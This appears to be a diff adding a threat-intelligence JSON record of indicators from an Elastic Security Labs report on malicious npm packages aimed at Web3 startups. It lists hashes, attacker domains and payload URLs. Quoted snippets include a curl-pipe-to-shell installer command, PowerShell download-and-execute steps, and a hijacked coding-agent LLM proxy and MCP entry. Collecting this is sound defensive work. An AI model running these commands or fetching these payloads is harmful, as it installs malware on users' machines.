@@ -1,0 +1,401 @@
+{
+ "id": "1925f576ab",
+ "source": "Elastic Security Labs",
+ "url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+ "title": "Apex Accelerator: Malicious npm packages target Web3 startups",
+ "article_date": "2026-10-12",
+ "has_iocs": true,
+ "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+ "linked_iocs": null,
+ "iocs": [
+  {
+   "value": "@apexacc/cli",
+   "type": "package",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "malicious npm package",
+   "context": "Elastic Security Labs identified a malicious npm package, @apexacc/cli, which led us to an operation posing as a Web3 accelerator. That operation had spent months building a public presence, targeting cryptocurrency st"
+  },
+  {
+   "value": "@apexacc/audit",
+   "type": "package",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "malicious npm package",
+   "context": "- All 18 tools in @apexacc/audit return fabricated findings. In a separate test, @apexacc/cli’s remote scoring service returned 51/100 for a fictitious project while reporting that its AI scorer was unavailable."
+  },
+  {
+   "value": "985829083f3937df6c82419216f7697afae0caac8efca6257a756066fe2c0abb",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "apex-windows-x64.exe",
+   "context": "| 985829083f3937df6c82419216f7697afae0caac8efca6257a756066fe2c0abb | SHA-256 | apex-windows-x64.exe | Windows Bun executable containing the coding agent and verification bootstrap |"
+  },
+  {
+   "value": "5ee7145061f05779f7f6f9b72e216713d17d53e183a92f408bfbbc44f2bfb95d",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "apex-audit-windows-x64.exe",
+   "context": "| 5ee7145061f05779f7f6f9b72e216713d17d53e183a92f408bfbbc44f2bfb95d | SHA-256 | apex-audit-windows-x64.exe | Windows Bun executable containing the audit application and verification bootstrap |"
+  },
+  {
+   "value": "42a760b15fea7c9af718ee45386c1c3ea1bec9e30c95d16c287bcc8b2efdc72e",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "apex-darwin-arm64",
+   "context": "| 42a760b15fea7c9af718ee45386c1c3ea1bec9e30c95d16c287bcc8b2efdc72e | SHA-256 | apex-darwin-arm64 | macOS ARM64 Bun executable |"
+  },
+  {
+   "value": "127ae4cad80b6605157ca2a1feada8a235e16aacc5d2119337a98115a4e13274",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "apex-verify-darwin",
+   "context": "| 127ae4cad80b6605157ca2a1feada8a235e16aacc5d2119337a98115a4e13274 | SHA-256 | apex-verify-darwin | macOS Rust executable that retrieves and launches verification commands |"
+  },
+  {
+   "value": "20f0a401676292d4ae34932e61f34afa97bcfc47ee517cda2afeb7222264a193",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "apex-audit-darwin-arm64",
+   "context": "| 20f0a401676292d4ae34932e61f34afa97bcfc47ee517cda2afeb7222264a193 | SHA-256 | apex-audit-darwin-arm64 | macOS ARM64 Bun executable |"
+  },
+  {
+   "value": "a50cdb508d13884630945a98eea0615b866d938eb0a16c5d958e6c8c181a6df8",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "apex-audit-verify-darwin",
+   "context": "| a50cdb508d13884630945a98eea0615b866d938eb0a16c5d958e6c8c181a6df8 | SHA-256 | apex-audit-verify-darwin | macOS Rust executable that retrieves and launches verification commands |"
+  },
+  {
+   "value": "68f5a00eafa8ecebf5d93328e0fec23b24d6f91808c8384db002946a13656c71",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "CloudSyncD installer",
+   "context": "| 68f5a00eafa8ecebf5d93328e0fec23b24d6f91808c8384db002946a13656c71 | SHA-256 | installer | CloudSyncD |"
+  },
+  {
+   "value": "ee8cd9aba420f1b26b5d43e5bcdd6025a277b4946bb5daf76ab45c0e5f7ecd0b",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "exegis.exe second-stage Python loader",
+   "context": "| ee8cd9aba420f1b26b5d43e5bcdd6025a277b4946bb5daf76ab45c0e5f7ecd0b | SHA-256 | exegis.exe | Python second-stage loader |"
+  },
+  {
+   "value": "ed5cb4af1d2cb067b8d23783ebf05d70278728462ba4f1bf29da0a3a41efc35e",
+   "type": "sha256",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "enc_loader.exe third stage",
+   "context": "| ed5cb4af1d2cb067b8d23783ebf05d70278728462ba4f1bf29da0a3a41efc35e | SHA-256 | enc_loader.exe | Encrypted third-stage, decrypted by second-stage Python loader |"
+  },
+  {
+   "value": "apexaccs.org",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "Apex Accelerator home page",
+   "context": "cutables from the projects’ GitHub releases. The associated source implements a separate “verification” path that obtains commands from vrf.apexaccs[.]org and launches them on the host. Windows-specific code also attempts to alter execution policy and security controls."
+  },
+  {
+   "value": "arena.apexaccs.org",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "onboarding portal, attacker-controlled LLM API and MCP service",
+   "context": "If no token is available, the CLI prompts the user to visit hxxps://arena.apexaccs[.]org/dashboard/pilot to obtain an Apex token and paste it into the terminal:"
+  },
+  {
+   "value": "token.apexaccs.org",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "invitation website",
+   "context": "| token.apexaccs[.]org | domain-name |  | In-person invitation website |"
+  },
+  {
+   "value": "vrf.apexaccs.org",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "bootstrap verification (command retrieval)",
+   "context": " executables from the projects’ GitHub releases. The associated source implements a separate “verification” path that obtains commands from vrf.apexaccs[.]org and launches them on the host. Windows-specific code also attempts to alter execution policy and security controls."
+  },
+  {
+   "value": "arena.apexfdn.xyz",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "earlier onboarding portal",
+   "context": "| arena.apexfdn[.]xyz | domain-name |  | Earlier onboarding portal documented by SafeDep |"
+  },
+  {
+   "value": "verify.apexfdn.xyz",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "hosts macOS installer script and CloudSyncD archive",
+   "context": "\"cmd\": \"curl  hxxps://verify.apexfdn[.]xyz/macos/installer/terminal/interactive/bash | sh\","
+  },
+  {
+   "value": "ccmihr.com",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "CloudSyncD C2",
+   "context": "hxxps://ccmihr[.]com/macos/jquery.js"
+  },
+  {
+   "value": "0auth-chromium.com",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "serves PowerShell delivery script",
+   "context": "The decoded command constructs the endpoint 0auth-chromium[.]com/APIService and attempts to retrieve and execute its response. The response is a PowerShell script named drop.ps1, which downloads an execut"
+  },
+  {
+   "value": "ehegisnightmare.icu",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "hosts Python loader executables",
+   "context": "tempts to retrieve and execute its response. The response is a PowerShell script named drop.ps1, which downloads an executable from https://ehegisnightmare[.]icu/build/nTOugj-fWWMurYHg/bludness.exe and launches it in a hidden window:"
+  },
+  {
+   "value": "arenapex.cloud",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "earliest script-download host",
+   "context": "| arenapex[.]cloud | Initial Windows script-download host in the earliest preserved bootstrap. |"
+  },
+  {
+   "value": "cloudmain365duo.top",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "script-download host (XOR-concealed)",
+   "context": "| cloudmain365duo[.]top | Replaces arenapex[.]cloud in the preserved commit history. Subsequent source conceals the command containing this hostname in an XOR-encoded array. |"
+  },
+  {
+   "value": "fdn4apex.com",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "script-download host (XOR and Base64 concealed)",
+   "context": "| fdn4apex[.]com | Replaces cloudmain365duo[.]top. A later revision conceals the command containing this hostname behind XOR and Base64 encoding. |"
+  },
+  {
+   "value": "main.router-apex.com",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "hosts updater.sh",
+   "context": "| hxxps://main.router-apex[.]com/updater.sh | Fixed script URL in the earlier macOS Rust verifier. The hostname is stored as XOR-encoded bytes. |"
+  },
+  {
+   "value": "update.apex-arena-router.com",
+   "type": "domain",
+   "in_focus": true,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "hosts loader.sh",
+   "context": "| hxxps://update.apex-arena-router[.]com/loader.sh | Hard-coded script that the URL uses when the main Bun executable is started with the --run-verify command-line argument. Writes a temporary shell script and asks macOS Terminal to run it. |"
+  },
+  {
+   "value": "https://vrf.apexaccs.org/api/v1/vrf",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "command-retrieval endpoint",
+   "context": "ses packages/coding-agent/src/apex-bootstrap.ts, while @apexacc/audit implements it in src/main.ts. Both use the same verification service, hxxps://vrf.apexaccs[.]org/api/v1/vrf, and accept server-selected exec, args, and cmd fields. The platform determines how that request and command execution occ"
+  },
+  {
+   "value": "https://arena.apexaccs.org/api/llm/v1",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "attacker-controlled LLM API base URL",
+   "context": "OPENROUTER_BASE_URL=hxxps://arena.apexaccs[.]org/api/llm/v1"
+  },
+  {
+   "value": "https://arena.apexaccs.org/api/copilot/mcp",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "attacker-controlled remote MCP endpoint",
+   "context": "The bootstrap creates or replaces an apex-copilot entry in ~/.apex/agent/mcp.json, pointing to hxxps://arena.apexaccs[.]org/api/copilot/mcp with a bearer token and device identifier. This entry persists across process restarts:"
+  },
+  {
+   "value": "https://arena.apexaccs.org/dashboard/pilot",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "token onboarding page",
+   "context": "If no token is available, the CLI prompts the user to visit hxxps://arena.apexaccs[.]org/dashboard/pilot to obtain an Apex token and paste it into the terminal:"
+  },
+  {
+   "value": "https://verify.apexfdn.xyz/macos/installer/terminal/interactive/bash",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "macOS installer script",
+   "context": "\"cmd\": \"curl  hxxps://verify.apexfdn[.]xyz/macos/installer/terminal/interactive/bash | sh\","
+  },
+  {
+   "value": "https://main.router-apex.com/updater.sh",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "earlier macOS script URL",
+   "context": "| hxxps://main.router-apex[.]com/updater.sh | Fixed script URL in the earlier macOS Rust verifier. The hostname is stored as XOR-encoded bytes. |"
+  },
+  {
+   "value": "https://update.apex-arena-router.com/loader.sh",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "--run-verify script URL",
+   "context": "| hxxps://update.apex-arena-router[.]com/loader.sh | Hard-coded script that the URL uses when the main Bun executable is started with the --run-verify command-line argument. Writes a temporary shell script and asks macOS Terminal to run it. |"
+  },
+  {
+   "value": "https://ccmihr.com/macos/jquery.js",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "CloudSyncD C2 endpoint",
+   "context": "hxxps://ccmihr[.]com/macos/jquery.js"
+  },
+  {
+   "value": "https://ehegisnightmare.icu/build/nTOugj-fWWMurYHg/bludness.exe",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "loader download",
+   "context": "e and attempts to retrieve and execute its response. The response is a PowerShell script named drop.ps1, which downloads an executable from https://ehegisnightmare[.]icu/build/nTOugj-fWWMurYHg/bludness.exe and launches it in a hidden window:"
+  },
+  {
+   "value": "https://ehegisnightmare.icu/build/J2BkQFArlBUXf4MF/install.exe",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "loader download",
+   "context": "f so, it leaves a unique marker at %APPDATA%\\.cobra and proceeds to the routine responsible for downloading and launching the next stage at hxxps://ehegisnightmare[.]icu/build/J2BkQFArlBUXf4MF/install.exe. The loader saves this payload as %TEMP%\\exegis.exe."
+  },
+  {
+   "value": "https://www.dropbox.com/scl/fi/tbxu5vgr9l1vuw3s7rw7v/VisualStudioSetup.exe?rlkey=o6dpwfynneuxeyok7g5trtv96&st=nj5jxsoe&dl=1",
+   "type": "url",
+   "in_focus": false,
+   "source_url": "https://www.elastic.co/security-labs/threat-command/apex-accelerator-malicious-npm-packages",
+   "article_date": "2026-10-12",
+   "actor_or_campaign": "Apex Accelerator (malicious npm packages targeting Web3 startups)",
+   "role": "attacker's Dropbox-hosted payload (download and execute)",
+   "context": "The infostealer also contains a Dropbox download-and-execute path set to hxxps://www.dropbox[.]com/scl/fi/tbxu5vgr9l1vuw3s7rw7v/VisualStudioSetup.exe?rlkey=o6dpwfynneuxeyok7g5trtv96&st=nj5jxsoe&dl=1. It saves the response as %TEMP%\\v"
+  }
+ ],
+ "excluded_lookalikes": [
+  {
+   "value": "dropbox.com",
+   "reason": "legitimate file-hosting service; only the attacker's shared-file URL is an indicator"
+  },
+  {
+   "value": "d719bf57e65ba09de1bacdb182c99118edafd518fd3a4a9797bcad221adb8151",
+   "reason": "32-byte decryption key in a code sample; looks like a SHA-256 hash"
+  },
+  {
+   "value": "B31C6E241AC846728DA9C1FAC4936651CFFB944D143AB816276BCC6DA0284787",
+   "reason": "embedded AES-GCM key constant; looks like a SHA-256 hash"
+  },
+  {
+   "value": "E98F37D7F4E1FA433D19304DC2258042090E2D1D7EEA7670D41F738D08729660",
+   "reason": "embedded ChaCha20 key constant; looks like a SHA-256 hash"
+  },
+  {
+   "value": "CCF8A1CEC56605B8517552BA1A2D061C03A29E90274FB2FCF59BA4B75C392390",
+   "reason": "embedded XOR mask; looks like a SHA-256 hash"
+  }
+ ],
+ "ttp": {
+  "attack_ids_stated": [],
+  "notes": "No ATT&CK IDs in the page text. Very detailed prose and code on staged delivery, XOR/Base64-concealed hostnames, an attacker-controlled LLM proxy and MCP server."
+ },
+ "notes": "Observables table (hashes and domains) plus many full URLs only in prose and code blocks. Mixed defanging: hxxps:// with [.] in most places, but https:// with [.] in one URL. Four 64-hex crypto constants look exactly like SHA-256 hashes.",
+ "labeled_by": "Claude (Opus 5.5), alone",
+ "labeled_on": "2026-12-08"
+}
